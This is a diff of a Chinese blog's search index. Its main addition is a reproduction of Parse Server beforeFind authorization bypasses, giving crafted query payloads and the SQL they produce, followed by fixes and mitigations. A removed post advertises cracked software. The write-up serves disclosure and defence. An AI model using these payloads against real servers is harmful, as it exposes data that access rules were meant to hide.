class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    end, exts = p + el, []</span><br><span class="line">    <span class="keyword">while</span> p + <span class="number">4</span> &lt;= min(end, len(b)):</span><br><span class="line">        t, l = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>], struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p+<span class="number">2</span>:p+<span class="number">4</span>])[<span class="number">0</span>]</span><br><span class="line">        exts.append((t, b[p+<span class="number">4</span>:p+<span class="number">4</span>+l])); p += <span class="number">4</span> + l</span><br><span class="line">    curves, fmts = [], []</span><br><span class="line">    <span class="keyword">for</span> t, body <span class="keyword">in</span> exts:</span><br><span class="line">        <span class="keyword">if</span> t == <span class="number">10</span> <span class="keyword">and</span> len(body) &gt;= <span class="number">2</span>:</span><br><span class="line">            nb = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, body[:<span class="number">2</span>])[<span class="number">0</span>]</span><br><span class="line">            <span class="keyword">if</span> len(body) &gt;= <span class="number">2</span> + nb:</span><br><span class="line">                curves = [x <span class="keyword">for</span> x <span class="keyword">in</span> struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;nb//<span class="number">2</span>&#125;</span>H&#x27;</span>, body[<span class="number">2</span>:<span class="number">2</span>+nb]) <span class="keyword">if</span> <span class="keyword">not</span> grease(x)]</span><br><span class="line">        <span class="keyword">elif</span> t == <span class="number">11</span> <span class="keyword">and</span> body:</span><br><span class="line">            fmts = list(body[<span class="number">1</span>:<span class="number">1</span>+body[<span class="number">0</span>]])</span><br><span class="line">    s = (<span class="string">f&quot;771,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(str(c) <span class="keyword">for</span> c <span class="keyword">in</span> ciphers <span class="keyword">if</span> <span class="keyword">not</span> grease(c)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(str(t) <span class="keyword">for</span> t, _ <span class="keyword">in</span> exts <span class="keyword">if</span> <span class="keyword">not</span> grease(t)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(map(str, curves)) + <span class="string">&quot;,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(map(str, fmts)))</span><br><span class="line">    <span class="keyword">return</span> hashlib.md5(s.encode()).hexdigest(), s</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    raw = open(sys.argv[<span class="number">1</span>], <span class="string">&#x27;rb&#x27;</span>).read()</span><br><span class="line">    cut = int(sys.argv[<span class="number">2</span>]) <span class="keyword">if</span> len(sys.argv) &gt; <span class="number">2</span> <span class="keyword">else</span> len(raw)</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        print(ja3(raw[:cut], strict=<span class="literal">True</span>)[<span class="number">0</span>])</span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">        print(<span class="string">&#x27;ERR&#x27;</span>, e)</span><br><span class="line">        print(<span class="string">&#x27;lenient&#x27;</span>, ja3(raw[:cut], strict=<span class="literal">False</span>)[<span class="number">0</span>])</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797985821651-clc0i-ja4_mss_split_3hao.png?v=2" alt="ClientHello 2015 B 在 MTU 1500 链路上被拆成 1448+567 两段" /></p>
-<p>可见只解析首段会直接丢掉近一半扩展，严格模式报错，宽松模式则算出错误哈希；即便做好了 TCP 流重组，Chrome 110+ 的扩展随机化也会让 JA3 在每次连接时变化。基于 ClientHello 做识别，先要正确完成 TCP 流重组，再结合 JA4、HTTP/2 以及应用层信息综合比对。</p>
-<p>以上测试均在公开反射器和本地 veth 环境中完成，未涉及任何业务站点的风控策略。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>TLS指纹</tag>
-        <tag>JA4</tag>
-        <tag>JA3</tag>
-        <tag>HTTP/2</tag>
-        <tag>指纹识别</tag>
       </tags>
   </entry>
   <entry>
@@ -2795,37 +2826,6 @@
         <tag>反向代理</tag>
         <tag>路径规范化</tag>
         <tag>CVE-2026-162295</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Win10怎么进高级模式重置系统</title>
-    <url>/2020/10/10/Win10%E6%80%8E%E4%B9%88%E8%BF%9B%E9%AB%98%E7%BA%A7%E6%A8%A1%E5%BC%8F%E9%87%8D%E7%BD%AE%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<p>在您使用 win10 系统的时候，您可能遇到一些不可逆的错误消息，例如蓝屏，无法正常进入系统等...</p>
-<p>这个时候就必须要恢复您的系统了，其实我是不想水文章的，可是还是有很多小伙伴问我怎么重置，一天重复 n 次这个内容确实有点吃不消，下面我来具体介绍一下恢复步骤：</p>
-<p>建议！：在不能开机的时候使用本功能，若是可以开机进入系统，直接到 win10 的设置里面搜索重置即可！！</p>
-<p><strong>1. 开机到转圈圈的这个界面，按住电源键强制重启，循环 3 次；</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/U80114a1cf4eb415b9df4a615c185fbe2Q.jpg" alt="img" /></strong></p>
-<p><strong>2. 直到出现 “选择一个选项” 的界面 “，点击 “疑难解答”;</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/U3bcfa29cdf2540e4878b4262fd68a1138.jpg" alt="img" /></strong></p>
-<p><strong>3. 点击 “重置此电脑”;</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/Ue40c0d894db344f5947e6b56f82f4a416.jpg" alt="img" /></strong></p>
-<p><strong>4. 点击 “保留我的文件” 或 “删除所有内容”(仅系统盘操作，不影响其他盘)；</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/U6e7652794d9747f29e7225333ddcfc58p.jpg" alt="img" /></strong></p>
-<p><strong>5. 电脑自动重启后，点击您的 “帐户名”;</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/Uae81eab5cdac48049d753874a002ba2eW.jpg" alt="img" /></strong></p>
-<p><strong>6、输入帐户密码，然后点击 “继续”，没密码留空，点继续；</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/U0d9c4916c1ae4d1d9caf955d75f3460fb.jpg" alt="img" /></strong></p>
-<p><strong>7、确认提示信息无误后，点击 “重置”;</strong></p>
-<p><strong><img data-src="https://ae01.alicdn.com/kf/U6c61fd39af9d46aaa62ec5125f5722fcR.jpg" alt="img" /></strong></p>
-<p>8. 这样就完成啦，是不是很简单，希望能帮到你</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uba76db8404a24f3ab92c66afcc66fa95W.jpg" alt="img" /></p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uf2d665f3ccf7442ea1f877302ccf7f7aF.png" alt="img" /></p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>重置</tag>
       </tags>
   </entry>
   <entry>
@@ -3496,8 +3496,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>OpenSSL</tag>
+        <tag>漏洞分析</tag>
         <tag>n8n</tag>
         <tag>Node.js</tag>
         <tag>isolated-vm</tag>
@@ -4706,8 +4706,8 @@
       </categories>
       <tags>
         <tag>漏洞复现</tag>
-        <tag>漏洞分析</tag>
         <tag>OpenSSL</tag>
+        <tag>漏洞分析</tag>
         <tag>CVE-2026-107495</tag>
         <tag>CVE-2026-72896</tag>
       </tags>
@@ -5192,6 +5192,119 @@
         <tag>Pacemaker</tag>
         <tag>resource-agents</tag>
         <tag>Redis</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Parse Server 的 beforeFind 条件被一个 $ne: null 从 SQL 里跳过</title>
+    <url>/2026/12/31/parse-server-beforefind-postgres-ne-null-skip/</url>
+    <content><![CDATA[<h2 id="beforefind-加的条件"><a class="anchor" href="#beforefind-加的条件">#</a> beforeFind 加的条件</h2>
+<p>在 parse-server 上做行级隔离，常见写法是在  <code>beforeFind</code>  回调里往这次请求的查询上补一个条件，让客户端读不到不该读的对象：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line">Parse.Cloud.beforeFind(<span class="string">&#x27;Doc&#x27;</span>, <span class="function">(<span class="params">&#123; query &#125;</span>) =&gt;</span> &#123;</span><br><span class="line">  query.containedIn(<span class="string">&#x27;state&#x27;</span>, [<span class="string">&#x27;public&#x27;</span>]);</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
+<p>按这个写法，客户端不管在 where 里填什么，生成的 SQL 里都应该带着  <code>&quot;state&quot; IN ('public')</code> 。12 月 22 日到 31 日，parse-server 连发四条 High 的公告，讲的都是这个前提在某些写法下不成立：GHSA-x3vp-846m-qmf3、GHSA-7grr-rm6x-57r7、GHSA-4h4q-xr73-xwxc、GHSA-p94v-h56j-2pc2。四条都没有 CVE 编号，公告都写明 Parse Server 8 不修。</p>
+<a id="more"></a>
+<p>四条公告的共同前提是：应用把  <code>beforeFind</code>  里追加的条件当成唯一的读限制。ACL、class 级权限照常生效，所以只影响「靠触发器收口」的部署；用 MongoDB 的部署不受 p94v 影响，这个洞只在 PostgreSQL 的适配器里。四条的修复 PR 依次是 #11011、#11047、#11048、#11050，后三条每条的源代码改动在 1~2 个文件。</p>
+<p>其中第四条 GHSA-p94v-h56j-2pc2 只影响 PostgreSQL，本文在 Postgres 上把它复现出来，顺带把四条变体在 9.13.0 的四个 alpha 版本上各测了一遍。下面每一条 SQL 都摘自 PostgreSQL 的语句日志，不是从代码里推的。</p>
+<h2 id="靶场"><a class="anchor" href="#靶场">#</a> 靶场</h2>
+<p>Debian 11，PostgreSQL 13.16，Node 26.12.1，npm 装受影响版本 9.13.0-alpha.14：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">npm install parse-server@9.13.0-alpha.14</span><br></pre></td></tr></table></figure>
+<p>配置文件把库指到本机 5432 的 parse 库，cloud 指向回调文件：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;appId&quot;</span>: <span class="string">&quot;repro&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;masterKey&quot;</span>: <span class="string">&quot;repro-master&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;databaseURI&quot;</span>: <span class="string">&quot;postgres://parse:parse@127.0.0.1:5432/parse&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;serverURL&quot;</span>: <span class="string">&quot;http://127.0.0.1:1337/parse&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;cloud&quot;</span>: <span class="string">&quot;./cloud/main.js&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;port&quot;</span>: <span class="number">1337</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>cloud/main.js</code>  里挂两个类，第二个类用来测嵌套键：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line">Parse.Cloud.beforeFind(<span class="string">&#x27;Doc&#x27;</span>, <span class="function">(<span class="params">&#123; query &#125;</span>) =&gt;</span> &#123;</span><br><span class="line">  query.containedIn(<span class="string">&#x27;state&#x27;</span>, [<span class="string">&#x27;public&#x27;</span>]);</span><br><span class="line">&#125;);</span><br><span class="line">Parse.Cloud.beforeFind(<span class="string">&#x27;Nested&#x27;</span>, <span class="function">(<span class="params">&#123; query &#125;</span>) =&gt;</span> &#123;</span><br><span class="line">  query.greaterThan(<span class="string">&#x27;meta.level&#x27;</span>, <span class="number">3</span>);</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
+<p>Doc 塞两个对象： <code>visible</code>  的 state 是 public， <code>hidden</code>  的 state 是 internal。Nested 塞三个： <code>visible</code> （meta.level=5）、 <code>hidden</code> （meta.level=1）、 <code>plain</code> （没有 meta 字段）。正常请求下 Doc 只回 visible，Nested 只回 visible。</p>
+<p>要看真实生成的 SQL，把语句日志打开：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">ALTER</span> <span class="keyword">SYSTEM</span> <span class="keyword">SET</span> log_statement = <span class="string">&#x27;all&#x27;</span>;</span><br><span class="line"><span class="keyword">SELECT</span> pg_reload_conf();</span><br></pre></td></tr></table></figure>
+<h2 id="buildwhereclause-里的-continue"><a class="anchor" href="#buildwhereclause-里的-continue">#</a> buildWhereClause 里的 continue</h2>
+<p>问题出在 PostgresStorageAdapter 的 buildWhereClause。它按 fieldName 逐个处理 query 的键，9.13.0-alpha.14 源码第 435 行是  <code>$ne</code>  的分支（430 行是  <code>$ne !== undefined</code>  的入口）：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (fieldValue.$ne === <span class="literal">null</span>) &#123;</span><br><span class="line">  patterns.push(<span class="string">`$<span class="subst">$&#123;index&#125;</span>:name IS NOT NULL`</span>);</span><br><span class="line">  values.push(fieldName);</span><br><span class="line">  index += <span class="number">1</span>;</span><br><span class="line">  <span class="keyword">continue</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>这个  <code>continue</code>  会跳出当前 fieldName 剩下的所有处理。巧的是，beforeFind 加的  <code>$in: ['public']</code>  和客户端的  <code>$ne: null</code>  会落在同一个 fieldValue 对象上， <code>&#123;&quot;$ne&quot;:null,&quot;$in&quot;:[&quot;public&quot;]&#125;</code> ，于是  <code>$in</code>  的 SQL 片段也没机会生成。</p>
+<p>函数开头还有一处早退，管的是 schema 里没有对应列的键，嵌套键正好落在这条路上（338 行判断这个列在不在，340 行判  <code>$exists === false</code> ，341 行 continue）：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!schema.fields[fieldName]) &#123;</span><br><span class="line">  <span class="comment">// as it won&#x27;t exist</span></span><br><span class="line">  <span class="keyword">if</span> (fieldValue &amp;&amp; fieldValue.$exists === <span class="literal">false</span>) &#123;</span><br><span class="line">    <span class="keyword">continue</span>;</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="一个-ne-null-的实测"><a class="anchor" href="#一个-ne-null-的实测">#</a> 一个 $ne: null 的实测</h2>
+<p>客户端只多发一个条件：</p>
+<figure class="highlight http"><table><tr><td class="code"><pre><span class="line">GET /parse/classes/Doc?where=&#123;&quot;state&quot;:&#123;&quot;$ne&quot;:null&#125;&#125;</span><br><span class="line"><span class="attribute">X-Parse-Application-Id</span>: repro</span><br></pre></td></tr></table></figure>
+<p>返回的 results 里  <code>visible</code>  和  <code>hidden</code>  都在。同时刻 PostgreSQL 日志里这条查询是：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> * <span class="keyword">FROM</span> <span class="string">&quot;Doc&quot;</span> <span class="keyword">WHERE</span> <span class="string">&quot;state&quot;</span> <span class="keyword">IS</span> <span class="keyword">NOT</span> <span class="literal">NULL</span></span><br><span class="line">  <span class="keyword">AND</span> (<span class="string">&quot;_rperm&quot;</span> <span class="keyword">IS</span> <span class="literal">NULL</span> <span class="keyword">OR</span> <span class="string">&quot;_rperm&quot;</span> &amp;&amp; <span class="built_in">ARRAY</span>[<span class="string">&#x27;*&#x27;</span>,<span class="string">&#x27;*&#x27;</span>])</span><br><span class="line"><span class="keyword">LIMIT</span> <span class="number">100</span></span><br></pre></td></tr></table></figure>
+<p>触发器要求的  <code>&quot;state&quot; IN ('public')</code>  连影子都没有。作为对照，不带 where 的那次请求生成的是  <code>WHERE &quot;state&quot; IN ('public') AND (...)</code> ，只返回 visible。再换  <code>&#123;&quot;state&quot;:&#123;&quot;$exists&quot;:true&#125;&#125;</code>  去试，SQL 里两个条件都在，还是只返回 visible。可见触发掉包的必须是  <code>$ne: null</code>  这一种。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798755619447-pcdaa-ps7_fig1_flow.png?v=2" alt="$ne: null 从请求走到 SQL 的路径" /></p>
+<p>同一个键上把客户端自己的  <code>$in</code>  也写上，即  <code>&#123;&quot;state&quot;:&#123;&quot;$ne&quot;:null,&quot;$in&quot;:[&quot;public&quot;]&#125;&#125;</code> ，生成的 SQL 和上面那条一模一样，客户端的  <code>$in</code>  和触发器的  <code>$in</code>  一起被  <code>continue</code>  丢掉。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798755622816-0u4ur-ps7_fig2_sql.png?v=2" alt="同一触发器下四种 where 生成的 SQL" /></p>
+<h2 id="嵌套键上的-exists-false"><a class="anchor" href="#嵌套键上的-exists-false">#</a> 嵌套键上的 $exists: false</h2>
+<p>Nested 类的触发条件是  <code>meta.level &gt; 3</code> 。发一个「这个键不存在」的查询：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line">GET /parse/classes/Nested?where=&#123;&quot;meta.level&quot;:&#123;&quot;$exists&quot;:false&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p>返回 visible、hidden、plain 三条。SQL 是：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> * <span class="keyword">FROM</span> <span class="string">&quot;Nested&quot;</span> <span class="keyword">WHERE</span> (<span class="string">&quot;_rperm&quot;</span> <span class="keyword">IS</span> <span class="literal">NULL</span> <span class="keyword">OR</span> <span class="string">&quot;_rperm&quot;</span> &amp;&amp; <span class="built_in">ARRAY</span>[<span class="string">&#x27;*&#x27;</span>,<span class="string">&#x27;*&#x27;</span>])</span><br><span class="line"><span class="keyword">LIMIT</span> <span class="number">100</span></span><br></pre></td></tr></table></figure>
+<p>WHERE 里只剩 ACL，meta 条件一条不剩。原因是  <code>schema.fields['meta.level']</code>  不存在，走的是函数开头那处早退， <code>$gt: 3</code>  和  <code>$exists: false</code>  一起被吞了。单字段那条还需要客户端把  <code>$ne: null</code>  塞进同一个条件对象，嵌套键这条只要一个  <code>$exists: false</code> 。</p>
+<h2 id="另外两个同族变体"><a class="anchor" href="#另外两个同族变体">#</a> 另外两个同族变体</h2>
+<p><code>where</code>  传数组（GHSA-7grr-rm6x-57r7）在 alpha.12 上同样能绕过。请求  <code>?where=[]</code> ，SQL 变成：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> * <span class="keyword">FROM</span> <span class="string">&quot;Doc&quot;</span> <span class="keyword">WHERE</span> (<span class="string">&quot;_rperm&quot;</span> <span class="keyword">IS</span> <span class="literal">NULL</span> <span class="keyword">OR</span> <span class="string">&quot;_rperm&quot;</span> &amp;&amp; <span class="built_in">ARRAY</span>[<span class="string">&#x27;*&#x27;</span>,<span class="string">&#x27;*&#x27;</span>])</span><br><span class="line"><span class="keyword">LIMIT</span> <span class="number">100</span></span><br></pre></td></tr></table></figure>
+<p>beforeFind 确实给这个空数组补了条件，但补上的是数组的命名属性；后面  <code>addReadACL</code>  用  <code>_.cloneDeep(query)</code>  复制查询时，数组的命名属性不会被带过去，条件就丢了。alpha.13 的修法是把空数组当无条件的查询转成对象，再把  <code>cloneDeep</code>  换成  <code>structuredClone</code> 。</p>
+<p>同一字段上再放一个列表或子查询条件（GHSA-4h4q-xr73-xwxc）在 alpha.13 上也能绕。先建一个 Allowed 类，里面一条 state=internal 的对象，然后：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;state&quot;</span>:&#123;<span class="attr">&quot;$select&quot;</span>:&#123;<span class="attr">&quot;query&quot;</span>:&#123;<span class="attr">&quot;className&quot;</span>:<span class="string">&quot;Allowed&quot;</span>,<span class="attr">&quot;where&quot;</span>:&#123;&#125;&#125;,<span class="attr">&quot;key&quot;</span>:<span class="string">&quot;state&quot;</span>&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p>子查询在服务器端被换成值列表时，旧代码把  <code>['internal']</code>  直接拼到已有的  <code>$in</code>  上，得到  <code>&quot;state&quot; IN ('public','internal')</code> ，两条都回。 <code>$in</code>  是「匹配任意一个」，触发器的限制和客户端的条件变成了或的关系。alpha.14 把同一个键上的第二个列表条件挪进  <code>$and</code>  单独一条，同样的请求返回空数组。</p>
+<h2 id="四个版本上的实测对照"><a class="anchor" href="#四个版本上的实测对照">#</a> 四个版本上的实测对照</h2>
+<p>对照只在 9.13.0 的 alpha 系列上做，每格的返回值都是客户端实际收到的 name 列表：</p>
+<table>
+<thead>
+<tr>
+<th>变体</th>
+<th>alpha.12</th>
+<th>alpha.13</th>
+<th>alpha.14</th>
+<th>alpha.15</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>where=[]</code></td>
+<td>hidden 也返回</td>
+<td>挡住</td>
+<td>挡住</td>
+<td>挡住</td>
+</tr>
+<tr>
+<td>同键  <code>$select</code></td>
+<td>hidden 也返回</td>
+<td>hidden 也返回</td>
+<td>挡住（返回  <code>[]</code> ）</td>
+<td>挡住</td>
+</tr>
+<tr>
+<td>同键  <code>$ne: null</code></td>
+<td>hidden 也返回</td>
+<td>hidden 也返回</td>
+<td>hidden 也返回</td>
+<td>挡住</td>
+</tr>
+<tr>
+<td>嵌套键  <code>$exists: false</code></td>
+<td>hidden 也返回</td>
+<td>hidden 也返回</td>
+<td>hidden 也返回</td>
+<td>挡住</td>
+</tr>
+</tbody>
+</table>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798755626196-4i7z6-ps7_fig3_matrix.png?v=2" alt="四个变体在四个 alpha 版本上的实测" /></p>
+<p>四条公告里的第一条 GHSA-x3vp-846m-qmf3 是另一种形态： <code>beforeFind</code>  直接返回对象列表时，include 和子查询不看这个列表，照样能读到被排除的对象。这一条没有在本机复测。它的修复是在配置里加了  <code>requestComplexity.allowInclude</code>  和  <code>requestComplexity.allowSubqueries</code>  两个开关，默认仍是 true，出问题的部署升级后要自己改成 false。</p>
+<h2 id="alpha15-改了什么"><a class="anchor" href="#alpha15-改了什么">#</a> alpha.15 改了什么</h2>
+<p>修复提交 ac4a6f3 把  <code>$ne === null</code>  分支的  <code>continue</code>  删了，改成查完再往下走；同时加了一个  <code>holdsForUnsetKey</code> ，用来判断「键不存在时这个运算符是否成立」，覆盖  <code>$exists: false</code> 、 <code>$ne: 非 null</code> 、 <code>$nin</code>  等几种。补丁后同一组请求的 SQL：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="comment">-- &#123;&quot;state&quot;:&#123;&quot;$ne&quot;:null&#125;&#125;</span></span><br><span class="line"><span class="keyword">SELECT</span> * <span class="keyword">FROM</span> <span class="string">&quot;Doc&quot;</span> <span class="keyword">WHERE</span> <span class="string">&quot;state&quot;</span> <span class="keyword">IS</span> <span class="keyword">NOT</span> <span class="literal">NULL</span> <span class="keyword">AND</span> <span class="string">&quot;state&quot;</span> <span class="keyword">IN</span> (<span class="string">&#x27;public&#x27;</span>) <span class="keyword">AND</span> (...)</span><br><span class="line"><span class="comment">-- &#123;&quot;meta.level&quot;:&#123;&quot;$exists&quot;:false&#125;&#125;</span></span><br><span class="line"><span class="keyword">SELECT</span> * <span class="keyword">FROM</span> <span class="string">&quot;Nested&quot;</span> <span class="keyword">WHERE</span> <span class="literal">FALSE</span> <span class="keyword">AND</span> (...)</span><br></pre></td></tr></table></figure>
+<p>第二条是修完之后的行为：键不存在时  <code>meta.level &gt; 3</code>  不可能成立，直接拼了  <code>WHERE FALSE</code> ，一条都不回。补丁还顺手把两个原先被静默忽略的写法改成报错：嵌套键上的  <code>$notContainedIn</code> ，以及在非数组字段上用多个值的  <code>$containsAll</code> 。这两个在 alpha.14 里不会绕过触发器，只是客户端条件悄悄不见了，现在会收到明确错误。</p>
+<h2 id="自查"><a class="anchor" href="#自查">#</a> 自查</h2>
+<p>翻自己代码里的  <code>beforeFind</code>  回调：只要它是往  <code>query</code>  上  <code>equalTo</code>  /  <code>containedIn</code>  /  <code>greaterThan</code>  追加条件，而不是返回一个新查询，就属于受影响写法。再看客户端能不能在同一个字段上自己带  <code>$ne: null</code> 、 <code>$exists: false</code> 、 <code>$select</code>  /  <code>$inQuery</code>  这类条件。两者同时成立时，这个字段上的限制就是假的。</p>
+<h2 id="处置"><a class="anchor" href="#处置">#</a> 处置</h2>
+<p>升级到 9.13.0-alpha.15 或更高。8.x 的公告写明了不修。</p>
+<p>如果短期内升不了， <code>beforeFind</code>  的写法可以绕开这一类问题：不要往请求的 query 上补条件，而是返回一个用  <code>Parse.Query.and</code>  把原查询和限制条件并起来的新查询。原查询的顶层条件会被当成独立的一项， <code>$ne: null</code>  继续跳也只跳它自己那一项。另外，对限制条件本来就该用 ACL 或 class 级权限兜底， <code>beforeFind</code>  只当第二道。用了 include 和子查询的部署，记得把上面那两个  <code>requestComplexity</code>  开关设成 false。</p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>PostgreSQL</tag>
+        <tag>漏洞分析</tag>
+        <tag>授权绕过</tag>
+        <tag>Parse Server</tag>
       </tags>
   </entry>
   <entry>
@@ -6643,8 +6756,8 @@
         <category>安全研究</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>OpenSSL</tag>
+        <tag>漏洞分析</tag>
         <tag>wolfSSL</tag>
         <tag>X509_verify_cert</tag>
         <tag>证书链</tag>
@@ -7220,32 +7333,6 @@
       </tags>
   </entry>
   <entry>
-    <title>最强卸载工具 IObit Uninstaller 特别版</title>
-    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
-    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
-<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
-<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
-<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
-<p><strong>更新日志</strong></p>
-<p>[v12.3]</p>
-<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
-<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
-<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
-<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
-<p>5. 修复了软件更新器中偶尔更新失败</p>
-<p>6. 修复了所有已知错误</p>
-<p><strong>版本特点</strong></p>
-<p>去效验、破解永久专业版，不便携绿色单文件</p>
-<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
-<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
-<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
-<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
-<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
-<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
-<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
-]]></content>
-  </entry>
-  <entry>
     <title>电脑没有声音解决方案</title>
     <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
     <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
@@ -7274,46 +7361,30 @@
       </tags>
   </entry>
   <entry>
-    <title>电脑没网络解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
-请务必跟进回答。<br />
-1. 请问您是路由器还是直连运营商网线宽带拨号？<br />
-2. 如上题，如果您是路由器，请问您手机连接同电脑路由器能上网吗？<br />
-（若是宽带拨号则忽略 2）<br />
-3. 您是 win 几的系统呢？<br />
-4. 请您打开您电脑的杀毒软件，找到该杀毒软件的断网修复，若是修复失败，请提供相关截图。<br />
-5. 在左下角开始菜单栏里面搜索 cmd，请（一定要以管理员身份运行（如果没找到管理员选项，请右键）），</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue6e7153dd4164fc8b41fc383c252ee57z.jpg" alt="img" /></p>
-<p>打开管理员的 CMD 后，请输入<br />
- netsh winsock reset</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ue8cd61bd3b804037a2a8fd40b26f3b5aC.jpg" alt="img" /><br />
-（注意符号注意空格，本条命令的绝对可以执行的，若是您无法执行，一定是您未按说明处理）<br />
-输入好以上命令后，请按回车等待，并且接着输入<br />
- netsh int ip reset c： \ resetlog.txt</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U7e0f05848c7b48f3ab50d801202e605cV.jpg" alt="img" /><br />
- 输入完成后按回车，等待，并且接着输入<br />
- sfc /scannow</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0c1fab96e88448ce9b28476225ac8995H.jpg" alt="img" /><br />
- 输入完成后，等进度条百分百，并且如果您是 win10 系统，请右键右下方的网络图标选中疑难解答，若非，请直接重启</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U1d739ae7043a4258afa9f974220b8641F.jpg" alt="img" /><br />
-6. 请提供本地连接 - 详细信息的截图（不懂打开本地连接，请百度）</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uca7b25e91e3644519c8cc990cd894499J.jpg" alt="img" /></p>
